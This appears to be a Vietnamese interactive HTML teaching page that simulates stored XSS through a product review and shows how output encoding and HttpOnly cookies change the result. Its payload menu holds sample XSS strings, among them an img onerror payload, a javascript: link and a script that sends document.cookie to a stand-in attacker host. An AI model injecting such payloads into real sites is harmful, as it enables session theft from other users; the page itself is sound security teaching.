@@ -1,0 +1,80 @@
+<!doctype html>
+<html lang="vi"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="embed-height" content="640">
+<title>Mô phỏng: XSS lưu trữ qua đánh giá sản phẩm</title>
+<style>
+:root{--bg:#f8fafc;--card:#fff;--text:#0f172a;--muted:#64748b;--line:#e2e8f0;--accent:#2563eb;--accent-soft:#eff6ff;--ok:#16a34a;--ok-soft:#f0fdf4;--warn:#d97706;--warn-soft:#fefce8;--err:#dc2626;--err-soft:#fef2f2;--mono:ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;--sans:system-ui,-apple-system,"Segoe UI",Roboto,Arial,sans-serif}
+@media (prefers-color-scheme:dark){:root{--bg:#0f172a;--card:#1e293b;--text:#f1f5f9;--muted:#94a3b8;--line:#334155;--accent:#3b82f6;--accent-soft:#172554;--ok:#22c55e;--ok-soft:#052e16;--warn:#f59e0b;--warn-soft:#3b2405;--err:#f87171;--err-soft:#3f0d0d}}
+*{box-sizing:border-box}html,body{margin:0;background:var(--bg);color:var(--text);font-family:var(--sans);font-size:14px;line-height:1.45}
+.wrap{max-width:900px;margin:0 auto;padding:10px 12px}h1{font-size:16px;margin:0 0 2px}.lead{color:var(--muted);font-size:13px;margin:0 0 8px}
+.controls{display:flex;flex-wrap:wrap;gap:6px;align-items:center;margin-bottom:8px}
+.btn{padding:6px 10px;border-radius:7px;border:1px solid var(--line);background:var(--card);color:var(--text);font-size:13px;font-weight:600;cursor:pointer;font-family:var(--sans)}
+.btn:hover{background:var(--accent-soft);border-color:var(--accent)}.btn.primary{background:var(--accent);border-color:var(--accent);color:#fff}.btn:disabled{opacity:.4;cursor:not-allowed}
+select{padding:6px;border-radius:7px;border:1px solid var(--line);background:var(--card);color:var(--text);font-size:13px;max-width:100%}
+label.tg{display:flex;gap:6px;align-items:center;font-size:13px;font-weight:600}
+.flow{display:grid;grid-template-columns:repeat(4,1fr);gap:6px;margin-bottom:8px}
+.node{background:var(--card);border:2px solid var(--line);border-radius:10px;padding:7px;min-height:150px;transition:border-color .2s,background .2s}
+.node h3{margin:0 0 4px;font-size:13px}.node .who{font-size:11.5px;color:var(--muted);margin-bottom:4px}
+.node.act{border-color:var(--accent);background:var(--accent-soft)}.node.bad{border-color:var(--err);background:var(--err-soft)}.node.good{border-color:var(--ok);background:var(--ok-soft)}
+.box{font-family:var(--mono);font-size:11.5px;white-space:pre-wrap;word-break:break-all;background:var(--bg);border:1px solid var(--line);border-radius:6px;padding:4px 5px;min-height:28px}
+.status{padding:7px 10px;border-radius:8px;border:1px solid var(--accent);background:var(--accent-soft);font-size:13.5px;min-height:40px}
+.status.err{background:var(--err-soft);border-color:var(--err)}.status.ok{background:var(--ok-soft);border-color:var(--ok)}
+.alertbox{margin-top:6px;border:2px solid var(--err);border-radius:8px;padding:5px 7px;font-size:12px;background:var(--card)}
+.review{border-top:1px dashed var(--line);padding-top:4px;margin-top:4px;font-size:12.5px}
+.note{font-size:11.5px;color:var(--muted);margin-top:6px}
+@media (max-width:620px){.flow{grid-template-columns:1fr 1fr}.node{min-height:120px}}
+</style></head><body><div class="wrap">
+<h1>Một đánh giá đi từ form tới trình duyệt của khách khác</h1>
+<p class="lead">Kẻ tấn công gửi đánh giá ở trang Áo thun Hello World. Bấm Bước tiếp để theo dữ liệu qua từng chặng. Bật hoặc tắt mã hoá đầu ra để so sánh.</p>
+<div class="controls">
+<select id="pl" aria-label="Nội dung đánh giá">
+<option value="Ao dep, giao nhanh!">Đánh giá bình thường</option>
+<option value="&lt;img src=x onerror=alert(document.cookie)&gt;">&lt;img src=x onerror=...&gt;</option>
+<option value="&lt;script&gt;fetch('//attacker.example/?c='+document.cookie)&lt;/script&gt;">&lt;script&gt; gửi cookie đi</option>
+<option value="Hang tot &lt;a href=&quot;javascript:alert(1)&quot;&gt;xem anh&lt;/a&gt;">Liên kết javascript:</option>
+<option value="&lt;b&gt;Size&lt;/b&gt; hoi rong &amp; dai">Chỉ có thẻ b và ký tự &amp;</option>
+</select>
+<label class="tg"><input type="checkbox" id="enc"> Mã hoá đầu ra (escapeHtml)</label>
+<label class="tg"><input type="checkbox" id="ho"> Cookie HttpOnly</label>
+</div>
+<div class="controls"><button class="btn primary" id="next">Bước tiếp</button><button class="btn" id="reset">Làm lại</button></div>
+<div class="flow">
+<div class="node" id="n0"><h3>1. Form đánh giá</h3><div class="who">Trình duyệt kẻ tấn công</div><div class="box" id="b0"></div></div>
+<div class="node" id="n1"><h3>2. API nhận</h3><div class="who">POST /api/products/1/reviews</div><div class="box" id="b1"></div></div>
+<div class="node" id="n2"><h3>3. CSDL lưu</h3><div class="who">bảng reviews, cột content</div><div class="box" id="b2"></div></div>
+<div class="node" id="n3"><h3>4. Trang của khách Bình</h3><div class="who">GET /products/1, HTML trả về</div><div class="box" id="b3"></div><div id="view"></div></div>
+</div>
+<div class="status" id="st">Chọn nội dung đánh giá rồi bấm Bước tiếp.</div>
+<p class="note">Mô phỏng không chạy payload thật: khung 4 chỉ cho biết trình duyệt sẽ làm gì với HTML nhận được.</p>
+</div>
+<script>
+const $=id=>document.getElementById(id);
+const esc=s=>String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;').replace(/'/g,'&#39;');
+let step=0;
+function payload(){const t=document.createElement('textarea');t.innerHTML=$('pl').value;return t.value}
+function render(){const p=payload(),enc=$('enc').checked,ho=$('ho').checked;
+ for(let i=0;i<4;i++){$('n'+i).className='node'+(i===step-1?' act':'');$('b'+i).textContent=''}
+ $('view').innerHTML='';const st=$('st');
+ if(step>=1){$('b0').textContent=p}
+ if(step>=2){$('b1').textContent='{"content": '+JSON.stringify(p)+'}'}
+ if(step>=3){$('b2').textContent=p}
+ if(step===1){st.className='status';st.textContent='Kẻ tấn công gõ nội dung vào form. Giao diện không chặn được gì: họ có thể gửi thẳng bằng curl.'}
+ if(step===2){st.className='status';st.textContent='API kiểm độ dài rồi nhận. Nội dung chỉ là chuỗi ký tự, chưa nguy hiểm ở bước này.'}
+ if(step===3){st.className='status';st.textContent='CSDL lưu nguyên văn. Lưu nguyên văn là đúng: việc làm sạch thuộc về lúc in ra, theo đúng ngữ cảnh.'}
+ if(step>=4){const out=enc?esc(p):p;$('b3').textContent='<p>'+out+'</p>';
+  const runs=!enc&&(/<script/i.test(p)||/\son\w+\s*=/i.test(p));const link=!enc&&/href\s*=\s*["']?\s*javascript:/i.test(p);const tags=!enc&&/<[a-z]/i.test(p);
+  let v='<div class="review"><b>Hiển thị:</b> ';
+  if(enc)v+=esc(p)+'</div>';else v+=esc(p.replace(/<[^>]*>/g,'').trim()||'(phần tử HTML, không thấy chữ)')+'</div>';
+  if(runs)v+='<div class="alertbox">Trình duyệt của Bình chạy script của kẻ tấn công trên trang CodeGym Shop.'+(ho?' Cookie phiên HttpOnly nên document.cookie không đọc được nó, nhưng script vẫn gọi API thay Bình, đọc dữ liệu trên trang và sửa giao diện.':' document.cookie đọc được cookie phiên và gửi đi.')+'</div>';
+  if(link)v+='<div class="alertbox">Có liên kết javascript:. Khi Bình bấm "xem anh", script chạy.</div>';
+  $('view').innerHTML=v;
+  if(enc){$('n3').className='node good';st.className='status ok';st.textContent='Mã hoá đầu ra: < thành &lt;, " thành &quot;... Trình duyệt hiện đúng chữ kẻ tấn công gõ, nhưng không tạo phần tử, không chạy script.'}
+  else if(runs||link){$('n3').className='node bad';st.className='status err';st.textContent='XSS lưu trữ: payload nằm trong CSDL và chạy trên trình duyệt của mọi khách mở trang, không riêng Bình.'+(ho?' HttpOnly chỉ giảm thiệt hại, không vá lỗi.':'')}
+  else if(tags){$('n3').className='node bad';st.className='status err';st.textContent='Chưa có script, nhưng thẻ HTML của khách đã thành phần tử thật trên trang. Cùng chỗ hổng này, một payload khác sẽ chạy được script.'}
+  else{$('n3').className='node good';st.className='status ok';st.textContent='Nội dung không có ký tự đặc biệt nên hiện bình thường. Thử một payload khác.'}}
+ $('next').disabled=step>=4}
+$('next').onclick=()=>{step=Math.min(4,step+1);render()};
+$('reset').onclick=()=>{step=0;render();$('st').className='status';$('st').textContent='Chọn nội dung đánh giá rồi bấm Bước tiếp.'};
+['pl','enc','ho'].forEach(id=>$(id).onchange=()=>{if(step>0)render()});
+render();$('st').textContent='Chọn nội dung đánh giá rồi bấm Bước tiếp.';
+</script></body></html>
